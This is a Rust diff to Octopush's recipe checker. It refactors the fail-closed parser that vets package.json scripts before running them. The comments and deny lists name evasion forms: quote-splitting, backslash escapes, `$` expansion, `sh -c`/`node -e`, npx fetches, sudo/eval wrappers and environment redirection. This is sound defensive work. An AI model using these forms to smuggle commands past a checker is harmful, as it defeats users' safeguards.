@@ -21,6 +21,7 @@
 //! ship-nothing rules, the secret guard and the command check.
 
 pub mod exec;
+mod grammar;
 pub mod preview;
 
 use std::path::{Path, PathBuf};
@@ -30,6 +31,9 @@ use serde_json::Value;
 
 use crate::permissions::{Decision, PolicyCtx, ToolCall};
 use crate::talk_procs::Posture;
+
+use grammar::{safe_name, safe_relative};
+pub use grammar::{parse_command, Call, Parsed, Scope};
 
 /// Where a workspace keeps its chosen recipe, relative to its root.
 pub const RUN_FILE: &str = ".octopush/run.json";
@@ -276,21 +280,6 @@ fn is_dir(path: &Path) -> bool {
     std::fs::symlink_metadata(path).is_ok_and(|m| m.file_type().is_dir())
 }
 
-/// A name a recipe may carry into a command or a URL unquoted: letters,
-/// digits, `.`, `_` and `-`, not starting with `.` or `-`. Pure.
-fn safe_name(name: &str) -> bool {
-    !name.is_empty()
-        && name.len() <= 100
-        && !name.starts_with('.')
-        && !name.starts_with('-')
-        && name.chars().all(|c| c.is_ascii_alphanumeric() || "._-".contains(c))
-}
-
-/// A relative path made of [`safe_name`]s, `/`-separated. Pure.
-fn safe_relative(path: &str) -> bool {
-    !path.is_empty() && path.split('/').all(safe_name)
-}
-
 /// `rel` joined with `name`, as a recipe's `cwd`. Pure.
 fn join_rel(rel: &str, name: &str) -> String {
     match (rel, name) {
@@ -335,7 +324,7 @@ pub fn infer(root: &Path) -> Vec<Recipe> {
         }
     }
     // Every recipe meets the one scope check ([`recipe_run`]), whatever its
-    // command: one that isn't resolved (a shape Octopush doesn't keep,
+    // command: one that isn't resolved (a line or a body outside the forms,
     // project package-manager settings, a link in scope) or is risky is
     // never offered on its own.
     let mut withheld: Option<String> = None;
@@ -452,9 +441,6 @@ pub fn risky(text: &str) -> Option<&'static str> {
     RISKY.iter().find(|w| lower.contains(*w)).copied()
 }
 
-/// Lifecycle scripts an install runs in the package itself.
-const INSTALL_HOOKS: &[&str] = &["preinstall", "install", "postinstall", "preprepare", "prepare", "postprepare"];
-
 /// How deep scripts may call scripts before Octopush stops following them
 /// (and refuses to run the recipe, since it can't show all it runs).
 pub const MAX_SCRIPT_DEPTH: usize = 8;
@@ -465,16 +451,19 @@ pub const MAX_SCRIPT_DEPTH: usize = 8;
 pub struct ScriptRun {
     /// Each package script, as (name, body), in the order they are reached.
     pub scripts: Vec<(String, String)>,
-    /// Project files run by a script or the line itself (`node scripts/x.js`,
-    /// `sh ./build.sh`), relative to the recipe's folder.
+    /// Project files an interpreter is given by a script or the line itself
+    /// (`node scripts/x.js`), relative to the recipe's folder. Each is hashed.
     pub files: Vec<String>,
+    /// Declared tools a script or the line itself starts (`vite`, `tsc`):
+    /// they load the project's own files and settings.
+    pub tools: Vec<String>,
     /// Scripts call scripts past [`MAX_SCRIPT_DEPTH`]: not followed to the end.
     pub too_deep: bool,
-    /// Scripts whose body uses the shell (`&`, `|`, `;`): shown whole, and
-    /// the recipe runs project code.
+    /// Scripts whose body chains commands with `&&`: shown whole, and the
+    /// recipe runs project code.
     pub shell: Vec<String>,
-    /// Scripts whose body runs code Octopush can't follow ([`unfollowable`]),
-    /// and why; an empty name is the recipe's own line. Such a recipe is
+    /// Scripts whose body isn't one of the forms Octopush follows
+    /// ([`parse_command`]), and why; an empty name is the recipe's own line. Such a recipe is
     /// never offered automatically nor taken as saved, and every script of
     /// the package is listed and checked ([`every`](Self::every)).
     pub unfollowed: Vec<(String, &'static str)>,
@@ -506,10 +495,24 @@ pub struct ScriptRun {
 }
 
 impl ScriptRun {
-    /// Whether what it runs is up to project code: a file, a shell line, or
-    /// something it can't follow.
+    /// Whether what it runs is up to project code: a file, a declared tool,
+    /// a chained line, or something it can't follow.
     pub fn runs_project_code(&self) -> bool {
-        !self.files.is_empty() || !self.shell.is_empty() || !self.resolved()
+        !self.files.is_empty() || !self.tools.is_empty() || !self.shell.is_empty() || !self.resolved()
+    }
+
+    /// Add the files and tools `parsed` names.
+    fn take(&mut self, parsed: &Parsed) {
+        for file in &parsed.files {
+            if !self.files.contains(file) {
+                self.files.push(file.clone());
+            }
+        }
+        for tool in &parsed.tools {
+            if !self.tools.contains(tool) {
+                self.tools.push(tool.clone());
+            }
+        }
     }
 
     /// Whether everything it runs could be resolved: no body or line Octopush
@@ -520,184 +523,31 @@ impl ScriptRun {
     }
 }
 
-/// Whether `text` has a quote inside a word (`se''rve`, `--name="x"`) or
-/// one left open: a quote may only start a word (after a space, a line's
-/// start or a shell operator) and end one. Pure.
-fn quote_inside_word(text: &str) -> bool {
-    let chars: Vec<char> = text.chars().collect();
-    let edge = |c: Option<&char>| c.is_none_or(|c| c.is_whitespace() || "&|;()<>".contains(*c));
-    let mut open: Option<char> = None;
-    for (i, c) in chars.iter().enumerate() {
-        match open {
-            None if *c == '"' || *c == '\'' => {
-                if !edge(i.checked_sub(1).and_then(|j| chars.get(j))) {
-                    return true;
-                }
-                open = Some(*c);
-            }
-            Some(q) if *c == q => {
-                if !edge(chars.get(i + 1)) {
-                    return true;
-                }
-                open = None;
-            }
-            _ => {}
+impl Scope {
+    /// What `pkg`, the `package.json` of a recipe's folder, declares for the
+    /// grammar ([`parse_command`]): its scripts with a body, and the
+    /// dependencies and dev dependencies it takes from the registry by a
+    /// plain version (`^6.0.0`, `latest`). A dependency given as a path, a
+    /// link, an alias, a URL or a workspace isn't one, and a package that
+    /// redirects what its dependencies resolve to (`overrides`,
+    /// `resolutions`, `pnpm`) declares none: a tool of theirs could be the
+    /// project's own unshown code. No package declares nothing. Pure.
+    pub fn of(pkg: Option<&Value>) -> Self {
+        let Some(pkg) = pkg else { return Self::default() };
+        let scripts = pkg.get("scripts").and_then(Value::as_object);
+        let scripts = scripts.map(|m| m.keys().filter(|name| node_script(pkg, name).is_some()).cloned().collect()).unwrap_or_default();
+        fn plain(spec: &Value) -> bool {
+            spec.as_str().is_some_and(|s| !s.is_empty() && s.chars().all(|c| c.is_ascii_alphanumeric() || " .^~<>=|*-+".contains(c)))
         }
+        let redirected = ["overrides", "resolutions", "pnpm"].iter().any(|key| pkg.get(*key).is_some());
+        let deps = ["dependencies", "devDependencies"]
+            .iter()
+            .filter(|_| !redirected)
+            .filter_map(|key| pkg.get(*key).and_then(Value::as_object))
+            .flat_map(|m| m.iter().filter(|(_, spec)| plain(spec)).map(|(name, _)| name.clone()))
+            .collect();
+        Self { scripts, deps }
     }
-    open.is_some()
-}
-
-/// Why Octopush can't follow a script body or a recipe's line, or `None`:
-/// [`parse_command`]'s refusal, the one parser for both. Pure.
-pub fn unfollowable(body: &str) -> Option<&'static str> {
-    parse_command(body).err()
-}
-
-/// What one command line or script body asks a package manager to do, as
-/// [`parse_command`] accepted it: the scripts it names, and whether it
-/// installs. The only source of both: nothing reads a line a second way.
-#[derive(Clone, Debug, Default, PartialEq, Eq)]
-pub struct Parsed {
-    /// The package scripts it names (`run <name>`, `test`, `start`).
-    pub calls: Vec<String>,
-    /// It installs (`install`, `ci`, a bare `yarn`): every script of the
-    /// package counts as reached ([`follow`]).
-    pub install: bool,
-}
-
-/// The only characters a line or body Octopush follows may hold, besides
-/// ASCII letters and digits, and `&&` between its parts.
-const SAFE_PUNCT: &str = " \t._-/:@=+,";
-
-/// Why a line with any other character fails closed.
-pub const SHELL_CHARS: &str =
-    "a shell character Octopush doesn't read (a quote, a parenthesis, a brace, a redirect, a pipe, a semicolon, a lone &, a newline, ! # % ~ or a non-ASCII letter)";
-
-/// Why a part that starts with a wrapper, or names a program past its
-/// first word, fails closed.
-pub const WRAPPER: &str =
-    "a wrapper or runner in front of another program (time, nice, nohup, exec, concurrently, run-s…), which can start what Octopush doesn't see";
-
-/// Programs that run the command they are given.
-const WRAPPERS: &[&str] = &[
-    "time", "nice", "nohup", "timeout", "gtimeout", "xargs", "exec", "command", "builtin", "sudo", "doas", "stdbuf", "ionice", "taskset",
-    "chrt", "caffeinate", "watch", "entr", "chronic", "flock", "setsid", "unbuffer", "script", "source", ".", "eval", "concurrently",
-    "npm-run-all", "npm-run-all2", "run-s", "run-p", "wait-on", "start-server-and-test", "dotenv-cli",
-];
-
-/// Whether `word`, past a part's first word, names a program a wrapper
-/// would run: a package manager (or a runner's `npm:` name), a way into
-/// another folder, a shell or an interpreter. Pure.
-fn names_a_program(word: &str) -> bool {
-    if SCRIPT_PREFIXES.iter().any(|p| word.starts_with(p)) {
-        return true;
-    }
-    let program = word.rsplit('/').next().unwrap_or(word);
-    PACKAGE_MANAGERS.contains(&program)
-        || matches!(program, "bun" | "bunx" | "npx" | "pnpx")
-        || ELSEWHERE.contains(&program)
-        || RUNNERS.contains(&program)
-        || program.starts_with("python")
-}
-
-/// The one parser for a recipe's line and every script body it reaches:
-/// what it asks a package manager to run, or why Octopush can't follow it.
-/// It doesn't parse deeper than it must; it fails closed on: a command
-/// substitution (`$(…)`, backticks), any other `$` (an expansion such as
-/// `${X:-serve}`), a backslash (`s\erve`), a quote inside a word
-/// (`se''rve`), a glob character (`*`, `?`, `[`), `eval`, an inline program
-/// (`sh -c`, `node -e`, `python -c`), a package fetched to run (`npx`,
-/// `pnpx`, `bunx`, `dlx`); then any character outside ASCII letters,
-/// digits and [`SAFE_PUNCT`] ([`SHELL_CHARS`]: a quote, `( ) { } < > | ;`,
-/// a lone `&`, a newline, `! # % ~`…), with only `&&` between parts; and,
-/// in any part, an environment assignment (`NAME=value`), an environment
-/// setter, a wrapper ([`WRAPPERS`]: `time npm start`), a program named past
-/// the first word ([`names_a_program`]: `nice npm run x`), or a package
-/// manager call outside [`package_manager_form`]'s allowlist. What it
-/// accepts is what [`follow`] follows. Pure.
-pub fn parse_command(body: &str) -> Result<Parsed, &'static str> {
-    // Nothing to run (a missing setup, an empty script) asks for nothing.
-    if body.trim().is_empty() {
-        return Ok(Parsed::default());
-    }
-    if body.contains("$(") || body.contains('`') {
-        return Err("a command substitution");
-    }
-    if body.contains('$') {
-        return Err("a shell expansion ($)");
-    }
-    if body.contains('\\') {
-        return Err("a backslash escape");
-    }
-    if quote_inside_word(body) {
-        return Err("a quote inside a word");
-    }
-    if body.contains(['*', '?', '[']) {
-        return Err("a glob");
-    }
-    let words: Vec<&str> = body
-        .split(|c: char| c.is_whitespace() || "&|;()".contains(c))
-        .map(|w| w.trim_matches(['"', '\'']))
-        .filter(|w| !w.is_empty())
-        .collect();
-    for (i, word) in words.iter().copied().enumerate() {
-        let program = word.rsplit('/').next().unwrap_or(word);
-        match program {
-            "eval" => return Err("eval"),
-            "npx" | "pnpx" | "bunx" | "dlx" => return Err("a package fetched to run (npx, dlx)"),
-            _ => {}
-        }
-        let inline: &[&str] = match program {
-            "sh" | "bash" | "zsh" | "dash" | "fish" => &["-c"],
-            "node" | "nodejs" | "bun" | "deno" => &["-e", "-p", "--eval", "--print"],
-            "ruby" | "perl" => &["-e"],
-            p if p.starts_with("python") => &["-c"],
-            _ => &[],
-        };
-        for arg in &words[i + 1..] {
-            if inline.contains(arg) {
-                return Err("an inline program (sh -c, node -e)");
-            }
-            if !arg.starts_with('-') {
-                break;
-            }
-        }
-    }
-    // The one rule past those: a small safe set of characters, and only
-    // `&&` between parts.
-    let safe = body.chars().all(|c| c.is_ascii_alphanumeric() || SAFE_PUNCT.contains(c) || c == '&');
-    if !safe || body.replace("&&", " ").contains('&') {
-        return Err(SHELL_CHARS);
-    }
-    let mut parsed = Parsed::default();
-    for part in body.split("&&") {
-        let words: Vec<&str> = part.split_whitespace().collect();
-        let Some(first) = words.first().copied() else { return Err(SHELL_CHARS) };
-        // An environment variable can point a package manager anywhere
-        // (`npm_config_workspace=web`): any assignment, any setter.
-        if words.iter().any(|w| is_assignment(w)) {
-            return Err("an environment assignment (NAME=value)");
-        }
-        if words.iter().copied().any(|w| ENV_SETTERS.contains(&w.rsplit('/').next().unwrap_or(w))) {
-            return Err("an environment setter (env, cross-env, dotenv)");
-        }
-        if WRAPPERS.contains(&first.rsplit('/').next().unwrap_or(first)) || words[1..].iter().any(|w| names_a_program(w)) {
-            return Err(WRAPPER);
-        }
-        package_manager_form(&words, &mut parsed)?;
-    }
-    Ok(parsed)
-}
-
-/// Programs that set the environment of the command they run.
-const ENV_SETTERS: &[&str] = &["env", "cross-env", "cross-env-shell", "dotenv", "dotenvx", "env-cmd", "direnv"];
-
-/// Whether `word` is a shell assignment, `NAME=value`. Pure.
-fn is_assignment(word: &str) -> bool {
-    word.split_once('=').is_some_and(|(name, _)| {
-        let mut chars = name.chars();
-        chars.next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_') && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
-    })
 }
 
 /// Settings files a package manager reads from the project.
@@ -760,249 +610,94 @@ pub fn pm_config(root: &Path, recipe: &Recipe) -> Option<String> {
     None
 }
 
-/// Package managers whose calls are read.
-const PACKAGE_MANAGERS: &[&str] = &["npm", "pnpm", "yarn"];
-/// Why a call to Bun fails closed.
-pub const BUN_WHY: &str = "bun, which preloads what bunfig.toml names and loads .env files on its own";
-/// Why a package-manager command other than the ones Octopush follows fails closed.
-pub const PM_OTHER: &str = "a package manager command Octopush doesn't follow (it follows only run <script>, test, start, install and ci)";
-/// Ways into another folder's scripts: a `cd`, a monorepo runner.
-const ELSEWHERE: &[&str] = &["cd", "pushd", "turbo", "nx", "lerna", "rush", "rushx", "ultra", "wsrun", "wireit"];
-/// Why a package manager's flag fails closed.
-const PM_FLAG: &str = "a package manager flag (--prefix, -C, --filter, --workspace…), which can run another package's scripts";
-
-/// What the package-manager call that starts `words` (one `&&` part,
-/// already past [`parse_command`]'s character, wrapper and environment
-/// rules) asks for, added to `parsed`, or why it isn't one Octopush
-/// follows. An allowlist, the same for a recipe's line and for every script
-/// body: `npm|pnpm|yarn run <name>`, `npm|pnpm|yarn test|start`, a bare
-/// `npm|pnpm|yarn install|ci`, and a bare `yarn` (an install), with no flag
-/// of the package manager's own (past the name, npm takes the script's
-/// arguments only after `--`; pnpm and yarn take them as they come). The
-/// script it names must be declared ([`follow`], [`plain_shape`]). Anything
-/// else fails closed: another command (`pack`, `version`, `rebuild`, `it`,
-/// a typo npm takes for one such as `isntall`, `restart`, `exec`, `dlx`,
-/// `workspace`, a script by its bare name…), a flag (`--prefix`, `-C`,
-/// `--dir`, `--cwd`, `-w`, `--filter`, `--if-present`…), an install with
-/// arguments, a bare `npm` or `pnpm`, any call to Bun ([`BUN_WHY`]), a `cd`,
-/// or a monorepo runner (turbo, nx, lerna, rush). Pure.
-fn package_manager_form(words: &[&str], parsed: &mut Parsed) -> Result<(), &'static str> {
-    let Some(first) = words.first().copied() else { return Ok(()) };
-    let program = first.rsplit('/').next().unwrap_or(first);
-    if ELSEWHERE.contains(&program) {
-        return Err("a call into another folder or a monorepo runner (cd, turbo, nx, lerna, rush)");
-    }
-    if program == "bun" {
-        return Err(BUN_WHY);
-    }
-    if !PACKAGE_MANAGERS.contains(&program) {
-        return Ok(());
-    }
-    let args = &words[1..];
-    let Some(&sub) = args.first() else {
-        // A bare `yarn` installs; a bare npm or pnpm isn't followed.
-        if program == "yarn" {
-            parsed.install = true;
-            return Ok(());
-        }
-        return Err(PM_OTHER);
-    };
-    if sub.starts_with('-') {
-        return Err(PM_FLAG);
-    }
-    // npm reads a flag before `--` as its own; the others pass what
-    // follows a script's name to the script.
-    let npm_flag = |rest: &[&str]| program == "npm" && rest.iter().take_while(|a| **a != "--").any(|a| a.starts_with('-'));
-    let name = match sub {
-        "install" | "ci" if args.len() > 1 => return Err("an install with arguments"),
-        "install" | "ci" => {
-            parsed.install = true;
-            return Ok(());
-        }
-        "run" => match args.get(1).copied() {
-            None => return Err(PM_OTHER),
-            Some(name) if name.starts_with('-') || npm_flag(&args[2..]) => return Err(PM_FLAG),
-            Some(name) => name,
-        },
-        "test" | "start" if npm_flag(&args[1..]) => return Err(PM_FLAG),
-        "test" | "start" => sub,
-        _ => return Err(PM_OTHER),
-    };
-    if !parsed.calls.iter().any(|c| c == name) {
-        parsed.calls.push(name.to_string());
-    }
-    Ok(())
-}
-
-/// Prefixes a runner such as `concurrently` puts before a script's name.
-const SCRIPT_PREFIXES: &[&str] = &["npm:", "pnpm:", "yarn:", "bun:"];
-
-/// Whether `name` matches `pattern`, a script name with at most a `*` glob
-/// in it (`watch-*`, as `concurrently "npm:watch-*"` takes it). Pure.
-fn glob_matches(pattern: &str, name: &str) -> bool {
-    match pattern.split_once('*') {
-        None => pattern == name,
-        Some((head, rest)) => {
-            let tail = rest.rsplit('*').next().unwrap_or(rest);
-            name.len() >= head.len() + tail.len() && name.starts_with(head) && name.ends_with(tail)
-        }
-    }
-}
-
-/// The package's scripts `text` names as a whole word, whatever runs them:
-/// `npm run serve`, `cross-env NODE_ENV=dev npm run serve`, `env … yarn
-/// serve`, `concurrently "npm:serve" "npm:watch-*"`. A word, quotes dropped
-/// and a runner's `npm:`/`pnpm:`/`yarn:`/`bun:` prefix too, that equals a
-/// script's name (or globs it) is a reference, fail-closed. Pure.
-pub fn script_refs(pkg: &Value, text: &str) -> Vec<String> {
-    let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) else { return Vec::new() };
-    let mut out: Vec<String> = Vec::new();
-    for raw in text.split(|c: char| c.is_whitespace() || "&|;()<>".contains(c)) {
-        let word = raw.trim_matches(['"', '\'']);
-        let word = SCRIPT_PREFIXES.iter().find_map(|p| word.strip_prefix(p)).unwrap_or(word);
-        if word.is_empty() || word.starts_with('-') || word.contains('=') {
-            continue;
-        }
-        for name in scripts.keys().filter(|n| glob_matches(word, n)) {
-            if !out.contains(name) {
-                out.push(name.clone());
-            }
-        }
-    }
-    out
-}
-
-/// The scripts `text` starts in `pkg`, and whether it installs: what
-/// [`parse_command`] accepted (nothing, when it accepted nothing: such a
-/// line is unfollowable and every script is listed anyway), and, to show
-/// and check more, never less, any word naming a script ([`script_refs`]).
-fn references(pkg: &Value, text: &str) -> (Vec<String>, bool) {
-    let Parsed { calls: mut scripts, install } = parse_command(text).unwrap_or_default();
-    for name in script_refs(pkg, text) {
-        if !scripts.contains(&name) {
-            scripts.push(name);
-        }
-    }
-    (scripts, install)
-}
-
-/// Interpreters whose first operand is a file they run.
-const RUNNERS: &[&str] = &[
-    "node", "nodejs", "nodemon", "node-dev", "sh", "bash", "zsh", "dash", "python", "python3", "ruby", "perl", "php", "tsx", "ts-node",
-    "ts-node-dev", "bun", "deno",
-];
-/// Runners whose first operand is always project code, whatever its name:
-/// `node .`, `node server`, `nodemon app`, `tsx watch src`.
-const NODE_RUNNERS: &[&str] = &["node", "nodejs", "nodemon", "node-dev", "tsx", "ts-node", "ts-node-dev"];
-/// Build tools that run what the project's own file says.
-const PROJECT_BUILDERS: &[(&str, &str)] = &[("make", "Makefile"), ("gmake", "Makefile")];
-/// Extensions of a file a runner's operand names as code.
-const CODE_EXTS: &[&str] = &[".js", ".mjs", ".cjs", ".jsx", ".ts", ".mts", ".cts", ".tsx", ".sh", ".bash", ".zsh", ".py", ".rb", ".pl", ".php"];
-
-/// The project files a command line runs: a program named by a relative
-/// path (`./build.sh`, `scripts/dev.sh`), or the file an interpreter is
-/// given (`node scripts/x.js`, `sh ./x.sh`, `python3 tools/gen.py`). Read
-/// per `&&`, `||`, `;` or `|` part, past variable assignments. Pure.
-pub fn files_in_line(line: &str) -> Vec<String> {
-    let mut files = Vec::new();
-    for part in line.split(['&', '|', ';']) {
-        let words: Vec<&str> = part
-            .split_whitespace()
-            .skip_while(|w| w.split_once('=').is_some_and(|(n, _)| !n.is_empty() && !n.starts_with('-')))
-            .collect();
-        let Some(first) = words.first().copied() else { continue };
-        let program = first.rsplit('/').next().unwrap_or(first);
-        if let Some((_, file)) = PROJECT_BUILDERS.iter().find(|(tool, _)| *tool == program) {
-            if !files.iter().any(|f| f == file) {
-                files.push(file.to_string());
-            }
-            continue;
-        }
-        let runner = RUNNERS.contains(&program) || program.starts_with("python");
-        if !runner && first.contains('/') && !first.starts_with('/') {
-            files.push(first.trim_start_matches("./").to_string());
-            continue;
-        }
-        if runner {
-            let operand = words[1..].iter().copied().find(|w| !w.starts_with('-') && *w != "run" && *w != "watch");
-            let any = NODE_RUNNERS.contains(&program);
-            if let Some(file) = operand.filter(|a| any || a.contains('/') || CODE_EXTS.iter().any(|e| a.ends_with(e))) {
-                let file = file.trim_start_matches("./").trim_end_matches('/');
-                files.push(if file.is_empty() { ".".to_string() } else { file.to_string() });
-            }
-        }
-    }
-    files
-}
-
-/// Follow `scripts` (and an install's hooks) in `pkg`: each script with its
+/// Follow `calls` (and an install) in `pkg`: each script with its
 /// `pre<name>` and `post<name>` (npm and yarn 1 run them; pnpm and newer
-/// yarn may), then the scripts and files its body runs, `depth` levels
-/// deep. A script already reached isn't followed again.
-fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mut ScriptRun) {
-    let mut names: Vec<String> = Vec::new();
-    for s in scripts {
-        names.extend([format!("pre{s}"), s.clone(), format!("post{s}")]);
+/// yarn may), then what its body starts, `depth` levels deep. A script is
+/// judged as it runs: its body with the words the call hands it
+/// ([`Call::args`]), by the one parser ([`parse_command`]), so a word passed
+/// down can't turn a followed body into another command. What the parser
+/// accepts is what is followed; what it doesn't is recorded
+/// ([`ScriptRun::unfollowed`]). An install counts every script of the
+/// package as reached: it runs more than the documented hooks
+/// (`prepublish`, `dependencies`, pnpm's `pnpm:devPreinstall`…). `judged`
+/// holds each (script, what ran) already judged, which also ends a cycle.
+fn follow(pkg: &Value, scope: &Scope, calls: &[Call], install: bool, depth: usize, run: &mut ScriptRun, judged: &mut Vec<(String, String)>) {
+    let mut reached: Vec<(String, String)> = Vec::new();
+    for call in calls {
+        reached.extend([
+            (format!("pre{}", call.script), String::new()),
+            (call.script.clone(), call.args.join(" ")),
+            (format!("post{}", call.script), String::new()),
+        ]);
     }
     if install {
-        // An install runs more than the documented hooks (`prepublish`,
-        // `dependencies`, pnpm's `pnpm:devPreinstall`…): every script of
-        // the package counts as reached, so all are shown and checked.
-        names.extend(INSTALL_HOOKS.iter().map(|h| h.to_string()));
-        if let Some(all) = pkg.get("scripts").and_then(Value::as_object) {
-            names.extend(all.keys().cloned());
-        }
+        reached.extend(scope.scripts.iter().map(|name| (name.clone(), String::new())));
     }
-    for name in names {
-        if run.scripts.iter().any(|(n, _)| *n == name) {
+    for (name, args) in reached {
+        let Some(body) = node_script(pkg, &name) else { continue };
+        let runs = if args.is_empty() { body.to_string() } else { format!("{body} {args}") };
+        if judged.iter().any(|(n, r)| *n == name && *r == runs) {
             continue;
         }
-        let Some(body) = node_script(pkg, &name) else { continue };
         if depth >= MAX_SCRIPT_DEPTH {
             run.too_deep = true;
             return;
         }
-        // One parser decides: what it accepted is what is followed, and a
-        // body it doesn't fully understand fails closed.
-        let parsed = parse_command(body);
-        match &parsed {
-            Err(why) => run.unfollowed.push((name.clone(), *why)),
-            Ok(p) if p.calls.iter().any(|called| pkg.get("scripts").and_then(|s| s.get(called)).is_none()) => {
-                run.unfollowed.push((name.clone(), UNDECLARED))
-            }
-            Ok(_) if body.contains('&') => run.shell.push(name.clone()),
-            Ok(_) => {}
+        judged.push((name.clone(), runs.clone()));
+        if !run.scripts.iter().any(|(n, _)| *n == name) {
+            run.scripts.push((name.clone(), body.to_string()));
         }
-        run.scripts.push((name, body.to_string()));
-        for file in files_in_line(body) {
-            if !run.files.contains(&file) {
-                run.files.push(file);
+        match parse_command(&runs, scope) {
+            Err(why) => {
+                if !run.unfollowed.contains(&(name.clone(), why)) {
+                    run.unfollowed.push((name, why));
+                }
             }
-        }
-        let Parsed { calls: mut inner, install: installs } = parsed.unwrap_or_default();
-        for name in script_refs(pkg, body) {
-            if !inner.contains(&name) {
-                inner.push(name);
+            Ok(parsed) => {
+                if body.contains('&') && !run.shell.contains(&name) {
+                    run.shell.push(name);
+                }
+                run.take(&parsed);
+                follow(pkg, scope, &parsed.calls, parsed.install, depth + 1, run, judged);
             }
         }
-        follow(pkg, &inner, installs, depth + 1, run);
     }
 }
 
-/// Why a body that calls a script its `package.json` doesn't declare fails
-/// closed: yarn would run a program of that name, npm `start` a `server.js`.
-pub const UNDECLARED: &str = "a call to a script its package.json doesn't declare (yarn would run a program of that name, npm start a server.js)";
+/// What couldn't be followed could start any script: every script of `pkg`
+/// counts as reached, so all are listed, judged and checked.
+fn add_every_script(pkg: &Value, scope: &Scope, run: &mut ScriptRun, judged: &mut Vec<(String, String)>) {
+    run.every = true;
+    follow(pkg, scope, &[], true, 0, run, judged);
+}
 
-/// What `scripts` (and an install) run in `pkg`, followed through every
-/// script a body calls, at most [`MAX_SCRIPT_DEPTH`] levels deep, with a
-/// cycle guard. Only scripts the package defines. Pure.
-pub fn package_scripts(pkg: &Value, scripts: &[String], install: bool) -> ScriptRun {
+/// What `recipe`'s own lines (its setup, then its command, the port
+/// placeholder put in) start in `pkg`, its folder's `package.json`:
+/// judged by the one parser and followed ([`follow`]); and why a line
+/// isn't followed, if one isn't. When a line or a reached body isn't
+/// followed, every script of the package is listed. Pure.
+fn reached(pkg: Option<&Value>, recipe: &Recipe) -> (ScriptRun, Option<&'static str>) {
+    let scope = Scope::of(pkg);
     let mut run = ScriptRun::default();
-    follow(pkg, scripts, install, 0, &mut run);
-    if !run.unfollowed.is_empty() {
-        add_every_script(pkg, &mut run);
+    let mut judged = Vec::new();
+    let mut why = None;
+    for line in [recipe.setup.as_deref(), recipe.command.as_deref()].into_iter().flatten() {
+        match parse_command(&with_port(line, Some(1)), &scope) {
+            Ok(parsed) => {
+                run.take(&parsed);
+                if let Some(pkg) = pkg {
+                    follow(pkg, &scope, &parsed.calls, parsed.install, 0, &mut run, &mut judged);
+                }
+            }
+            Err(e) => {
+                why.get_or_insert(e);
+            }
+        }
     }
-    run
+    if let Some(pkg) = pkg.filter(|_| why.is_some() || !run.unfollowed.is_empty()) {
+        add_every_script(pkg, &scope, &mut run, &mut judged);
+    }
+    (run, why)
 }
 
 /// The most `package.json` files the workspace scan reads.
@@ -1053,45 +748,6 @@ pub fn workspace_packages(root: &Path) -> (Vec<(String, Value)>, bool) {
     (found, false)
 }
 
-/// What couldn't be resolved could run any script: add every script of
-/// `pkg` that isn't listed yet, with the files it runs, so all are shown
-/// and checked.
-fn add_every_script(pkg: &Value, run: &mut ScriptRun) {
-    run.every = true;
-    let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) else { return };
-    for (name, body) in scripts {
-        let Some(body) = body.as_str() else { continue };
-        if run.scripts.iter().any(|(n, _)| n == name) {
-            continue;
-        }
-        if let Some(why) = unfollowable(body) {
-            run.unfollowed.push((name.clone(), why));
-        } else if body.contains(['&', '|', ';']) {
-            run.shell.push(name.clone());
-        }
-        run.scripts.push((name.clone(), body.to_string()));
-        for file in files_in_line(body) {
-            if !run.files.contains(&file) {
-                run.files.push(file);
-            }
-        }
-    }
-}
-
-/// The package scripts a recipe's own lines start in `pkg` (every form
-/// [`references`] reads), and whether they install.
-fn line_scripts(pkg: &Value, recipe: &Recipe) -> (Vec<String>, bool) {
-    let (mut scripts, mut install) = references(pkg, &with_port(recipe.setup.as_deref().unwrap_or(""), Some(1)));
-    let (more, installs) = references(pkg, &with_port(recipe.command.as_deref().unwrap_or(""), Some(1)));
-    for name in more {
-        if !scripts.contains(&name) {
-            scripts.push(name);
-        }
-    }
-    install |= installs;
-    (scripts, install)
-}
-
 /// The package.json in `dir`, when it is a plain file that parses.
 fn package_in(dir: &Path) -> Option<Value> {
     read_small(&dir.join("package.json")).and_then(|t| serde_json::from_str::<Value>(&t).ok()).filter(Value::is_object)
@@ -1100,129 +756,43 @@ fn package_in(dir: &Path) -> Option<Value> {
 /// The Python setup inference writes when a project has no `.venv` yet.
 const VENV_SETUP: &str = "python3 -m venv .venv && .venv/bin/python -m pip install -e .";
 
-/// The setups Octopush keeps: a package manager's install, or a Python
-/// project's (the ones inference writes).
-const PLAIN_SETUPS: &[&str] = &["npm install", "npm ci", "pnpm install", "yarn install", "yarn", "uv sync", "poetry install", VENV_SETUP];
-
-/// Why a line that isn't one of the shapes Octopush keeps fails closed.
-pub const UNPLAIN: &str =
-    "a command other than the shapes Octopush keeps (a package script by name, a declared program's --help, the static preview or a known test runner)";
-
-/// Whether `recipe` is one of the only shapes Octopush ever keeps as chosen
-/// or offers on its own:
-/// - the built-in static preview: a page, no command, no setup;
-/// - `npm|pnpm|yarn run <script>`, or `npm|pnpm|yarn test|start`,
-///   naming a script its folder's `package.json` declares (yarn would run
-///   a program of that name otherwise, npm `start` a
-///   `server.js`), with no flag of the package manager's own
-///   ([`parse_command`]) and plain words for the script;
-/// - a declared program's `--help`: `node <its package.json bin> --help`,
-///   `cargo run [--quiet] [--bin <name>] -- --help`, `go run . --help`,
-///   `go run main.go --help`, `uv run|poetry run <name> --help`,
-///   `.venv/bin/<name> --help`;
-/// - a known test runner: `cargo test`, `go test ./...`, and pytest
-///   through uv, Poetry, the `.venv` or `python3 -m`.
-///
-/// Bun is never a plain shape: it preloads what `bunfig.toml` names and
-/// loads `.env` files on its own ([`BUN_WHY`]).
-///
-/// A setup, if any, is a plain install ([`PLAIN_SETUPS`]). Anything else,
-/// a wrapper (`time`, `nice`, `env`) included, isn't. Reads the folder's
-/// `package.json`, runs nothing.
-pub fn plain_shape(root: &Path, recipe: &Recipe) -> bool {
-    if recipe.setup.as_deref().is_some_and(|s| !PLAIN_SETUPS.contains(&s)) {
-        return false;
-    }
-    let Some(command) = recipe.command.as_deref() else {
-        return recipe.setup.is_none();
-    };
-    if recipe.kind == RecipeKind::Static {
-        return false;
-    }
-    let line = with_port(command, Some(1));
-    if line.is_empty() || !line.chars().all(|c| c.is_ascii_alphanumeric() || " ._-/:@=".contains(c)) {
-        return false;
-    }
-    let words: Vec<&str> = line.split(' ').collect();
-    if words.iter().any(|w| w.is_empty()) {
-        return false;
-    }
